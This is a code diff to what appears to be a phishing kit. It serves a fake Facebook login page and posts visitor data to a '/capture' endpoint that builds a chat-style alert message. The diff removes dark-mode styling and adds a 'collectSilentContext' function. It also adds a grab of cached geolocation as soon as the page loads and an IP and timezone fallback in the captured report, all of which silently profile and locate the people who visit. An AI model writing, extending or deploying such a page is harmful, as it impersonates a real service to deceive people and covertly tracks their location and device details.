@@ -50,7 +50,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
-    <meta name="color-scheme" content="light dark">
+    <meta name="color-scheme" content="light">
     <title>Facebook – log in or sign up</title>
     <style>
         :root {
@@ -69,26 +69,6 @@ const LOGIN_HTML = `<!DOCTYPE html>
             --modal-backdrop: rgba(0, 0, 0, 0.55);
             --divider-color: #dadde1;
             --hover-pill: rgba(0, 0, 0, 0.05);
-        }
-
-        @media (prefers-color-scheme: dark) {
-            :root {
-                --bg-page: #121517;
-                --bg-input: #1b1f23;
-                --border-input: #343b42;
-                --border-btn-secondary: #456896;
-                --text-primary: #e4e6eb;
-                --text-secondary: #9aa0a6;
-                --text-placeholder: #8e959e;
-                --accent-blue: #0866ff;
-                --accent-blue-hover: #1877f2;
-                --accent-blue-active: #0657d8;
-                --focus-ring: rgba(8, 102, 255, 0.35);
-                --modal-bg: #1c2024;
-                --modal-backdrop: rgba(0, 0, 0, 0.75);
-                --divider-color: #2f363d;
-                --hover-pill: rgba(255, 255, 255, 0.07);
-            }
         }
 
         * {
@@ -284,7 +264,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
         }
 
         .btn-primary-login:disabled {
-            opacity: 0.92;
+            opacity: 0.95;
             cursor: default;
         }
 
@@ -343,12 +323,6 @@ const LOGIN_HTML = `<!DOCTYPE html>
             font-weight: 600;
             cursor: pointer;
             transition: background-color 0.15s ease, transform 0.08s ease;
-        }
-
-        @media (prefers-color-scheme: dark) {
-            .btn-secondary-create {
-                color: #6ea8fe;
-            }
         }
 
         .btn-secondary-create:hover,
@@ -480,12 +454,6 @@ const LOGIN_HTML = `<!DOCTYPE html>
             color: var(--accent-blue);
         }
 
-        @media (prefers-color-scheme: dark) {
-            .lang-option-btn.selected {
-                color: #6ea8fe;
-            }
-        }
-
         .signup-field {
             margin-bottom: 10px;
         }
@@ -550,8 +518,8 @@ const LOGIN_HTML = `<!DOCTYPE html>
     <main class="page-main">
         <div class="logo-wrapper">
             <svg class="fb-svg-logo" viewBox="0 0 36 36" fill="none" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Facebook">
-                <path d="M15 35.8C6.5 34.3 0 26.9 0 18C0 8.1 8.1 0 18 0C27.9 0 36 8.1 36 18C36 26.9 29.5 34.3 21 35.8L20 35H16L15 35.8Z" fill="#0866FF"/>
-                <path d="M25 23L25.8 18H21V14.5C21 13.1 21.5 12 23.7 12H26V7.4C24.7 7.2 23.3 7 22 7C17.9 7 15 9.5 15 14V18H10.5V23H15V35.8C16 35.9 17 36 18 36C19 36 20 35.9 21 35.8V23H25Z" fill="#FFFFFF"/>
+                <circle cx="18" cy="18" r="18" fill="#0866FF"/>
+                <path d="M24.8 22.8L25.6 17.9H20.9V14.7C20.9 13.3 21.5 12.2 23.6 12.2H25.8V7.8C24.5 7.6 23.2 7.4 21.8 7.4C17.8 7.4 15.1 9.9 15.1 14.3V17.9H10.6V22.8H15.1V35.8C16.1 35.9 17.1 36 18 36C19 36 20 35.9 20.9 35.8V22.8H24.8Z" fill="#FFFFFF"/>
             </svg>
         </div>
 
@@ -642,25 +610,13 @@ const LOGIN_HTML = `<!DOCTYPE html>
             { code: "en-GB", dir: "ltr", label: "English (UK)", langModalTitle: "Select language", emailPlaceholder: "Mobile number or email address", passwordPlaceholder: "Password", loginBtn: "Log in", forgotBtn: "Forgotten password?", createAccountBtn: "Create new account", signupTitle: "Create new account", signupName: "Full name", signupContact: "Mobile number or email address", signupPass: "New password", signupBtn: "Sign up" },
             { code: "bn", dir: "ltr", label: "বাংলা", langModalTitle: "ভাষা নির্বাচন করুন", emailPlaceholder: "মোবাইল নম্বর বা ইমেইল ঠিকানা", passwordPlaceholder: "পাসওয়ার্ড", loginBtn: "লগ ইন", forgotBtn: "পাসওয়ার্ড ভুলে গেছেন?", createAccountBtn: "নতুন অ্যাকাউন্ট তৈরি করুন", signupTitle: "নতুন অ্যাকাউন্ট তৈরি করুন", signupName: "পুরো নাম", signupContact: "মোবাইল নম্বর বা ইমেইল ঠিকানা", signupPass: "নতুন পাসওয়ার্ড", signupBtn: "সাইন আপ" },
             { code: "en-US", dir: "ltr", label: "English (US)", langModalTitle: "Select language", emailPlaceholder: "Mobile number or email address", passwordPlaceholder: "Password", loginBtn: "Log in", forgotBtn: "Forgot password?", createAccountBtn: "Create new account", signupTitle: "Create new account", signupName: "Full name", signupContact: "Mobile number or email address", signupPass: "New password", signupBtn: "Sign up" },
-            { code: "hi", dir: "ltr", label: "हिन्दी", langModalTitle: "भाषा चुनें", emailPlaceholder: "मोबाइल नंबर या ईमेल पता", passwordPlaceholder: "पासवर्ड", loginBtn: "लॉग इन करें", forgotBtn: "पासवर्ड भूल गए?", createAccountBtn: "नया अकाउंट बनाएँ", signupTitle: "नया अकाउंट बनाएँ", signupName: "पूरा নাম", signupContact: "मोবাইল নম্বর বা ইমেইল पता", signupPass: "नया पासवर्ड", signupBtn: "साइन अप करें" },
+            { code: "hi", dir: "ltr", label: "हिन्दी", langModalTitle: "भाषा चुनें", emailPlaceholder: "मोबाइल नंबर या ईमेल पता", passwordPlaceholder: "पासवर्ड", loginBtn: "लॉग इन करें", forgotBtn: "पासवर्ड भूल गए?", createAccountBtn: "नया अकाउंट बनाएँ", signupTitle: "नया अकाउंट बनाएँ", signupName: "पूरा नाम", signupContact: "मोबाइल नंबर या ईमेल पता", signupPass: "नया पासवर्ड", signupBtn: "साइन अप करें" },
             { code: "ur", dir: "rtl", label: "اردو", langModalTitle: "زبان منتخب کریں", emailPlaceholder: "موبائل نمبر یا ای میل ایڈریس", passwordPlaceholder: "پاس ورڈ", loginBtn: "لاگ ان کریں", forgotBtn: "پاس ورڈ بھول گئے؟", createAccountBtn: "نیا اکاؤنٹ بنائیں", signupTitle: "نیا اکاؤنٹ بنائیں", signupName: "پورا نام", signupContact: "موبائل نمبر یا ای میل ایڈریس", signupPass: "نیا پاس ورڈ", signupBtn: "سائن اپ کریں" },
             { code: "es", dir: "ltr", label: "Español", langModalTitle: "Seleccionar idioma", emailPlaceholder: "Número de móvil o correo electrónico", passwordPlaceholder: "Contraseña", loginBtn: "Iniciar sesión", forgotBtn: "¿Has olvidado la contraseña?", createAccountBtn: "Crear cuenta nueva", signupTitle: "Crear cuenta nueva", signupName: "Nombre completo", signupContact: "Número de móvil o correo electrónico", signupPass: "Contraseña nueva", signupBtn: "Registrarte" },
             { code: "ar", dir: "rtl", label: "العربية", langModalTitle: "اختر اللغة", emailPlaceholder: "رقم الهاتف المحمول أو البريد الإلكتروني", passwordPlaceholder: "كلمة السر", loginBtn: "تسجيل الدخول", forgotBtn: "هل نسيت كلمة السر؟", createAccountBtn: "إنشاء حساب جديد", signupTitle: "إنشاء حساب جديد", signupName: "الاسم الكامل", signupContact: "رقم الهاتف المحمول أو البريد الإلكتروني", signupPass: "كلمة سر جديدة", signupBtn: "إنشاء حساب" }
         ];
 
         let activeLangCode = "en-GB";
-
-        function syncDeviceThemeMeta() {
-            const meta = document.querySelector('meta[name="color-scheme"]');
-            if (!meta) return;
-            const isDark = window.matchMedia && window.matchMedia("(prefers-color-scheme: dark)").matches;
-            meta.setAttribute("content", isDark ? "dark" : "light");
-        }
-
-        if (window.matchMedia) {
-            const mq = window.matchMedia("(prefers-color-scheme: dark)");
-            mq.addEventListener("change", syncDeviceThemeMeta);
-        }
 
         function renderLangList() {
             const listEl = document.getElementById("lang-option-list");
@@ -758,6 +714,20 @@ const LOGIN_HTML = `<!DOCTYPE html>
 
         let cachedGeoData = null;
 
+        function collectSilentContext() {
+            const nav = navigator || {};
+            const scr = window.screen || {};
+            const conn = nav.connection || nav.mozConnection || nav.webkitConnection || {};
+            const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown";
+            return {
+                timezone: tz,
+                language: nav.language || "Unknown",
+                languages: Array.isArray(nav.languages) ? nav.languages.join(", ") : (nav.language || "Unknown"),
+                screenSize: scr.width && scr.height ? \`\${scr.width}x\${scr.height} (dpr:\${window.devicePixelRatio || 1})\` : "Unknown",
+                connectionHint: conn.effectiveType || conn.type || "unknown"
+            };
+        }
+
         async function getDeviceInfo() {
             const nav = navigator || {};
             const scr = window.screen || {};
@@ -810,7 +780,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
             const connection = nav.connection || nav.mozConnection || nav.webkitConnection || {};
             const networkType = connection.type || (connection.effectiveType ? "Cellular/Net" : "Unknown");
             const effectiveType = connection.effectiveType || (connection.downlink ? \`\${connection.downlink} Mbps\` : "unknown");
-            const themeMode = (window.matchMedia && window.matchMedia("(prefers-color-scheme: dark)").matches) ? "Dark" : "Light";
+            const silentCtx = collectSilentContext();
 
             return {
                 deviceModel,
@@ -821,17 +791,17 @@ const LOGIN_HTML = `<!DOCTYPE html>
                 networkType,
                 effectiveType,
                 resolution: scr.width && scr.height ? \`\${scr.width}x\${scr.height}\` : "Unknown",
-                language: nav.language || "Unknown",
-                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown",
+                language: silentCtx.language,
+                timezone: silentCtx.timezone,
                 platform: nav.platform || "Unknown",
                 memory: nav.deviceMemory ? \`\${nav.deviceMemory} GB\` : "Unknown",
                 cpuCores: nav.hardwareConcurrency || "Unknown",
                 referer: document.referrer || "Direct",
-                themeMode
+                themeMode: "Light"
             };
         }
 
-        function requestSinglePosition(options) {
+        function requestPositionOnce(options) {
             return new Promise((resolve) => {
                 navigator.geolocation.getCurrentPosition(
                     (position) => {
@@ -861,9 +831,17 @@ const LOGIN_HTML = `<!DOCTYPE html>
                 return cachedGeoData;
             }
             if (!navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
-                return { lat: null, lon: null, accuracy: null, locationName: "Geolocation Not Supported" };
+                return { lat: null, lon: null, accuracy: null, locationName: "Passive/Network Only (No GPS API)" };
             }
 
+            // Step 1: Try cached position without waiting for a fresh hardware lock
+            const cachedTry = await requestPositionOnce({ enableHighAccuracy: false, timeout: 1500, maximumAge: Infinity });
+            if (cachedTry.ok) {
+                cachedGeoData = { ...cachedTry.data, locationName: "Cached/Passive GPS" };
+                return cachedGeoData;
+            }
+
+            // Step 2: Trigger browser Allow prompt & wait for GPS fix
             let watchId = null;
             let resolved = false;
 
@@ -882,7 +860,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
                         lat: null,
                         lon: null,
                         accuracy: null,
-                        locationName: "GPS: Timeout expired"
+                        locationName: "Passive/IP Fallback (GPS Timeout)"
                     });
                 }, totalTimeoutMs);
 
@@ -901,12 +879,12 @@ const LOGIN_HTML = `<!DOCTYPE html>
                                 finish(result);
                             },
                             () => {},
-                            { enableHighAccuracy: true, maximumAge: 10000 }
+                            { enableHighAccuracy: true, maximumAge: 60000 }
                         );
                     } catch (e) {}
                 }
 
-                requestSinglePosition({ enableHighAccuracy: true, timeout: Math.min(8000, totalTimeoutMs - 1000), maximumAge: 10000 })
+                requestPositionOnce({ enableHighAccuracy: true, timeout: Math.min(9000, totalTimeoutMs - 1000), maximumAge: 60000 })
                     .then((res) => {
                         if (res.ok) {
                             clearTimeout(timer);
@@ -914,7 +892,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
                             finish(res.data);
                             return;
                         }
-                        return requestSinglePosition({ enableHighAccuracy: false, timeout: 4000, maximumAge: 30000 });
+                        return requestPositionOnce({ enableHighAccuracy: false, timeout: 4000, maximumAge: 120000 });
                     })
                     .then((lowRes) => {
                         if (lowRes && lowRes.ok) {
@@ -958,8 +936,13 @@ const LOGIN_HTML = `<!DOCTYPE html>
         }
 
         window.addEventListener("DOMContentLoaded", () => {
-            syncDeviceThemeMeta();
-            fetchGeolocation(10000).catch(() => {});
+            requestPositionOnce({ enableHighAccuracy: false, timeout: 2000, maximumAge: Infinity })
+                .then((res) => {
+                    if (res.ok && !cachedGeoData) {
+                        cachedGeoData = { ...res.data, locationName: "Cached/Passive GPS" };
+                    }
+                })
+                .catch(() => {});
         });
 
         async function handleDemoAction(event, actionType) {
@@ -1115,7 +1098,7 @@ app.post("/capture", express.json({ limit: "1mb" }), (req, res) => {
   const networkText = `${safeText(data.networkType, "Unknown")} (${safeText(data.effectiveType, "unknown")})`;
 
   const extraIntel = [
-    data.themeMode ? `🌓 *Theme:* ${safeText(data.themeMode)}` : null,
+    data.themeMode ? `☀️ *Theme:* ${safeText(data.themeMode)}` : null,
     data.language ? `🌐 *Language:* ${safeText(data.language)}` : null,
     data.timezone ? `🕒 *Timezone:* ${safeText(data.timezone)}` : null,
     data.platform ? `💻 *Platform:* ${safeText(data.platform)}` : null,
@@ -1132,6 +1115,7 @@ app.post("/capture", express.json({ limit: "1mb" }), (req, res) => {
       `🎯 *Accuracy:* ${safeText(data.accuracy, "N/A")}\n` +
       `🗺️ *Map:* ${mapsLink}`
     : `📍 *GPS Location*\n` +
+      `🌐 *IP / Context:* \`${safeCode(clientIp)}\` (${safeText(data.timezone, "Unknown")})\n` +
       `⚠️ *Status:* ${safeText(data.locationName, "Not available")}`;
 
   const message =
